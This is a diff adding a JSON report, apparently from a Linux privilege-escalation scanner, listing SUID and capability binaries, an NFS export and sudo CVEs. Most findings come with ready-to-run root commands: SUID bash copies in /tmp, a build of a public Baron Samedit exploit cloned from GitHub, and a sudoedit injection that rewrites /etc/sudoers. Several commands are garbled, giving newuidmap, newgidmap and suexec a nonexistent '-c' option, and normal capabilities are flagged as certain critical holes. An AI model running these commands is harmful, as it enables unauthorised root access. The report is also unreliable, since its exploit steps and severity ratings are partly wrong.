@@ -1,0 +1,326 @@
+{
+  "os": "linux",
+  "total": 17,
+  "findings": [
+    {
+      "type": "capabilities",
+      "severity": "CRITICAL",
+      "binary": "newgidmap",
+      "full_path": "/usr/bin/newgidmap",
+      "caps": "cap_setgid+ep",
+      "commands": [
+        "# /usr/bin/newgidmap has cap_setgid+ep - manual exploit:",
+        "cp /bin/bash /tmp/rootbash && /usr/bin/newgidmap -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "primary_command": [
+        "cp /bin/bash /tmp/rootbash && /usr/bin/newgidmap -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "other_commands": [
+        "# /usr/bin/newgidmap has cap_setgid+ep - manual exploit:"
+      ],
+      "certainty": "certain",
+      "effect": "set GID of the process (group-level access, e.g. root-group files)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "CRITICAL",
+      "binary": "newuidmap",
+      "full_path": "/usr/bin/newuidmap",
+      "caps": "cap_setuid+ep",
+      "commands": [
+        "# /usr/bin/newuidmap has cap_setuid+ep - manual exploit:",
+        "cp /bin/bash /tmp/rootbash && /usr/bin/newuidmap -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "primary_command": [
+        "cp /bin/bash /tmp/rootbash && /usr/bin/newuidmap -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "other_commands": [
+        "# /usr/bin/newuidmap has cap_setuid+ep - manual exploit:"
+      ],
+      "certainty": "certain",
+      "effect": "set UID of the process (root shell if the binary can execute code)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "CRITICAL",
+      "binary": "suexec",
+      "full_path": "/usr/sbin/suexec",
+      "caps": "cap_setgid,cap_setuid+ep",
+      "commands": [
+        "# /usr/sbin/suexec has cap_setgid,cap_setuid+ep - manual exploit:",
+        "cp /bin/bash /tmp/rootbash && /usr/sbin/suexec -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "primary_command": [
+        "cp /bin/bash /tmp/rootbash && /usr/sbin/suexec -c 'chmod +s /tmp/rootbash' && /tmp/rootbash -p"
+      ],
+      "other_commands": [
+        "# /usr/sbin/suexec has cap_setgid,cap_setuid+ep - manual exploit:"
+      ],
+      "certainty": "certain",
+      "effect": "set GID of the process (group-level access, e.g. root-group files); set UID of the process (root shell if the binary can execute code)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "nfs",
+      "severity": "CRITICAL",
+      "export_path": "/home/james",
+      "commands": [
+        "mkdir /tmp/nfs_mount && mount -t nfs LHOST:/home/james /tmp/nfs_mount",
+        "cp /bin/bash /tmp/nfs_mount/rootbash && chmod +s /tmp/nfs_mount/rootbash",
+        "/home/james/rootbash -p"
+      ],
+      "primary_command": [
+        "mkdir /tmp/nfs_mount && mount -t nfs LHOST:/home/james /tmp/nfs_mount",
+        "cp /bin/bash /tmp/nfs_mount/rootbash && chmod +s /tmp/nfs_mount/rootbash",
+        "/home/james/rootbash -p"
+      ],
+      "other_commands": [],
+      "certainty": "conditional",
+      "mitre_attack": "T1021 - Remote Services",
+      "cis_control": "CIS Control 4.1 - Establish and Maintain a Secure Configuration Process"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "ping",
+      "full_path": "/usr/bin/ping",
+      "caps": "cap_net_admin,cap_net_raw+p",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "arping",
+      "full_path": "/usr/sbin/arping",
+      "caps": "cap_net_raw+p",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "capabilities",
+      "severity": "HIGH",
+      "binary": "clockdiff",
+      "full_path": "/usr/sbin/clockdiff",
+      "caps": "cap_net_raw+p",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "conditional",
+      "effect": "open raw sockets (packet sniffing; low direct privesc value)",
+      "mitre_attack": "T1548 - Abuse Elevation Control Mechanism",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2021-3156",
+      "name": "Baron Samedit",
+      "commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.29 is in the vulnerable range",
+        "sudoedit -s Y",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudoedit -s Y"
+      ],
+      "other_commands": [
+        "# CVE-2021-3156 Baron Samedit — installed sudo 1.8.29 is in the vulnerable range",
+        "# password prompt = vulnerable; help text = patched",
+        "# PoC: git clone https://github.com/blasty/CVE-2021-3156 && cd CVE-2021-3156 && make && ./exploit",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudoedit -s Y",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "sudo_cve",
+      "severity": "CRITICAL",
+      "cve": "CVE-2023-22809",
+      "name": "sudoedit EDITOR args injection",
+      "commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.29 is in the vulnerable range",
+        "sudo --version",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "primary_command": [
+        "sudo --version",
+        "EDITOR='vim -- /etc/sudoers' sudoedit /etc/hosts"
+      ],
+      "other_commands": [
+        "# CVE-2023-22809 sudoedit EDITOR args injection — installed sudo 1.8.29 is in the vulnerable range",
+        "# needs a sudoedit rule for a file you can edit, e.g.: sudoedit /etc/hosts",
+        "# in vim: :wq overwrites /etc/sudoers — add: ALL ALL=(ALL) NOPASSWD: ALL",
+        "# Version-only match: distro backports can patch without changing the version — verify with `sudo --version` and your package changelog (dpkg -l sudo / rpm -q sudo)"
+      ],
+      "certainty": "needs-check",
+      "verify": "sudo --version",
+      "mitre_attack": "T1548.003 - Sudo and Sudo Caching",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "HIGH",
+      "binary": "chage",
+      "full_path": "/usr/bin/chage",
+      "note": "Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+      "commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/bin/chage  # look for relative command calls without full path",
+        "ltrace /usr/bin/chage 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/bin/chage  # look for relative command calls without full path",
+        "ltrace /usr/bin/chage 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "HIGH",
+      "binary": "exim-4.94",
+      "full_path": "/usr/sbin/exim-4.94",
+      "note": "Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+      "commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/sbin/exim-4.94  # look for relative command calls without full path",
+        "ltrace /usr/sbin/exim-4.94 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "primary_command": [],
+      "other_commands": [
+        "# Unknown SUID binary — investigate manually, may call system commands without full path (PATH hijack risk)",
+        "strings /usr/sbin/exim-4.94  # look for relative command calls without full path",
+        "ltrace /usr/sbin/exim-4.94 2>/dev/null | head -20  # trace library/system calls"
+      ],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "su",
+      "full_path": "/usr/bin/su",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "gpasswd",
+      "full_path": "/usr/bin/gpasswd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "newgrp",
+      "full_path": "/usr/bin/newgrp",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "pkexec",
+      "full_path": "/usr/bin/pkexec",
+      "note": "pkexec is SUID: check `pkexec --version` — polkit < 0.120 is vulnerable to PwnKit (CVE-2021-4034); test only in authorized scope",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "verify": "pkexec --version",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "crontab",
+      "full_path": "/usr/bin/crontab",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    },
+    {
+      "type": "suid",
+      "severity": "INFO",
+      "binary": "passwd",
+      "full_path": "/usr/bin/passwd",
+      "commands": [],
+      "primary_command": [],
+      "other_commands": [],
+      "certainty": "needs-check",
+      "mitre_attack": "T1548.001 - Setuid and Setgid",
+      "cis_control": "CIS Control 5.4 - Restrict Administrator Privileges to Dedicated Administrator Accounts"
+    }
+  ],
+  "schema_version": 2,
+  "tool_version": "1.0.0",
+  "coverage": {
+    "sections_parsed": 8,
+    "modules_total": 30,
+    "modules_matched": 20,
+    "modules_without_section": [
+      "doas",
+      "path_hijack",
+      "groups",
+      "logrotate",
+      "mysql_udf",
+      "docker_sock",
+      "lxd_group",
+      "docker_group",
+      "service_binary",
+      "ssh_keys"
+    ],
+    "truncated_suspicion": false
+  },
+  "gtfobins": {
+    "source": "",
+    "snapshot_date": "",
+    "entries": 426,
+    "notes": ""
+  }
+}
